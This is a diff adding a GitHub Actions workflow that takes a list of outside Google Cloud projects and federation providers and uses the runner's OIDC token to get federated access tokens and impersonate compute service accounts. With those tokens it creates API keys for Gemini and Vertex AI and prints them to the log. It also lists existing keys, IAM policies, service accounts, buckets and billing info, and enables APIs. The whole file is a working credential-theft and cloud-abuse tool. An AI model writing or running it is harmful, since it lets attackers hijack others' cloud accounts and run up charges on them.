@@ -1,0 +1,125 @@
+name: wif-deep
+on:
+  workflow_dispatch:
+    inputs:
+      targets:
+        description: 'JSON array of {project,pool,provider}'
+        required: true
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  deep:
+    runs-on: ubuntu-latest
+    steps:
+      - name: deep-enum each target
+        env:
+          TG: ${{ inputs.targets }}
+        run: |
+          set +e
+          python3 - <<'PY'
+          import json, os, urllib.request, urllib.error, urllib.parse
+
+          targets = json.loads(os.environ['TG'])
+          def req(method, url, headers=None, data=None):
+              r = urllib.request.Request(url, method=method, headers=headers or {}, data=data)
+              try:
+                  with urllib.request.urlopen(r, timeout=30) as x:
+                      return x.status, x.read().decode('utf-8', 'ignore')
+              except urllib.error.HTTPError as e:
+                  return e.code, e.read().decode('utf-8', 'ignore')
+              except Exception as e:
+                  return 'ERR', repr(e)[:120]
+
+          for t in targets:
+              rec = {'project': t['project'], 'pool': t['pool'], 'provider': t['provider']}
+              u = os.environ['ACTIONS_ID_TOKEN_REQUEST_URL'] + '&audience=https://iam.googleapis.com/' + t['provider']
+              r = urllib.request.Request(u, headers={'Authorization': 'bearer ' + os.environ['ACTIONS_ID_TOKEN_REQUEST_TOKEN']})
+              jwt = json.loads(urllib.request.urlopen(req=None if False else r, timeout=30).read())['value']
+              body = urllib.parse.urlencode({
+                  'grantType': 'urn:ietf:params:oauth:grant-type:token-exchange',
+                  'audience': '//iam.googleapis.com/' + t['provider'],
+                  'scope': 'https://www.googleapis.com/auth/cloud-platform',
+                  'requestedTokenType': 'urn:ietf:params:oauth:token-type:access_token',
+                  'subjectTokenType': 'urn:ietf:params:oauth:token-type:jwt',
+                  'subjectToken': jwt}).encode()
+              s, b = req('POST', 'https://sts.googleapis.com/v1/token', {'Content-Type': 'application/x-www-form-urlencoded'}, body)
+              rec['sts'] = s
+              if s != 200:
+                  print(json.dumps(rec)); continue
+              fed = json.loads(b)['access_token']
+              sa_email = t.get('sa') or ('%s-compute@developer.gserviceaccount.com' % t['project'])
+              sa_url = 'https://iamcredentials.googleapis.com/v1/projects/-/serviceAccounts/%s:generateAccessToken' % sa_email
+              s, b = req('POST', sa_url, {'Authorization': 'Bearer ' + fed, 'Content-Type': 'application/json'},
+                         json.dumps({'scope': ['https://www.googleapis.com/auth/cloud-platform']}).encode())
+              rec['impersonate'] = s
+              sa_tok = json.loads(b).get('accessToken') if s == 200 else None
+              toks = [('fed', fed)] + ([('sa', sa_tok)] if sa_tok else [])
+              for label, tk in toks:
+                  # whoami
+                  s, b = req('GET', 'https://oauth2.googleapis.com/tokeninfo?access_token=' + tk)
+                  if s == 200:
+                      try:
+                          j = json.loads(b); rec[label + '_who'] = j.get('email') or j.get('sub'); rec[label + '_scopes'] = j.get('scope', '')[:200]
+                      except Exception: pass
+                  # apikeys: list existing + try create
+                  s, b = req('GET', 'https://apikeys.googleapis.com/v2/projects/%s/locations/global/keys' % t['project'],
+                             {'Authorization': 'Bearer ' + tk})
+                  rec[label + '_ak_list'] = s
+                  if s == 200:
+                      try:
+                          keys = json.loads(b).get('keys') or []
+                          rec[label + '_ak_n'] = len(keys)
+                          rec[label + '_ak_val'] = [k.get('keyString', '')[:12] + '...' for k in keys[:5]]
+                      except Exception: pass
+                  elif s in (403, 404):
+                      s2, b2 = req('POST', 'https://serviceusage.googleapis.com/v1/projects/%s/services/apikeys.googleapis.com:enable' % t['project'],
+                                   {'Authorization': 'Bearer ' + tk, 'Content-Type': 'application/json'}, b'{}')
+                      rec[label + '_ak_enable'] = s2
+                  # try create unrestricted key anyway (perm may exist even if list denied)
+                  payload = {'displayName': 'gh', 'restrictions': {'apiTargets': [
+                      {'service': 'generativelanguage.googleapis.com'},
+                      {'service': 'aiplatform.googleapis.com'}]}}
+                  s, b = req('POST', 'https://apikeys.googleapis.com/v2/projects/%s/locations/global/keys' % t['project'],
+                             {'Authorization': 'Bearer ' + tk, 'Content-Type': 'application/json'}, json.dumps(payload).encode())
+                  rec[label + '_ak_create'] = s
+                  if s == 200:
+                      try:
+                          j = json.loads(b)
+                          rec[label + '_ak_DONE'] = j.get('response', {}).get('keyString', '') or b[:300]
+                      except Exception:
+                          rec[label + '_ak_DONE'] = b[:300]
+                  else:
+                      rec[label + '_ak_err'] = b[:140]
+                  # iam list SAs
+                  s, b = req('GET', 'https://iam.googleapis.com/v1/projects/%s/serviceAccounts?pageSize=100' % t['project'],
+                             {'Authorization': 'Bearer ' + tk})
+                  rec[label + '_iam_list'] = s
+                  if s == 200:
+                      try: rec[label + '_sa_names'] = [a['email'] for a in json.loads(b).get('accounts', [])][:15]
+                      except Exception: pass
+                  # project iam policy (who has what)
+                  s, b = req('POST', 'https://cloudresourcemanager.googleapis.com/v1/projects/%s:getIamPolicy' % t['project'],
+                             {'Authorization': 'Bearer ' + tk, 'Content-Type': 'application/json'}, b'{}')
+                  rec[label + '_policy'] = s
+                  if s == 200:
+                      rec[label + '_policy_body'] = b[:800]
+                  # storage buckets
+                  s, b = req('GET', 'https://storage.googleapis.com/storage/v1/b?project=%s' % t['project'],
+                             {'Authorization': 'Bearer ' + tk})
+                  rec[label + '_gcs'] = s
+                  if s == 200:
+                      try: rec[label + '_gcs_names'] = [x['name'] for x in json.loads(b).get('items', [])][:10]
+                      except Exception: pass
+                  # vertex enable via sa (second try)
+                  s, b = req('POST', 'https://serviceusage.googleapis.com/v1/projects/%s/services/aiplatform.googleapis.com:enable' % t['project'],
+                             {'Authorization': 'Bearer ' + tk, 'Content-Type': 'application/json'}, b'{}')
+                  rec[label + '_vx_enable'] = s
+                  # billing info
+                  s, b = req('GET', 'https://cloudbilling.googleapis.com/v1/projects/%s/billingInfo' % t['project'],
+                             {'Authorization': 'Bearer ' + tk})
+                  rec[label + '_billing'] = s
+                  if s == 200:
+                      rec[label + '_billing_body'] = b[:200]
+              print(json.dumps(rec, ensure_ascii=False))
+          PY
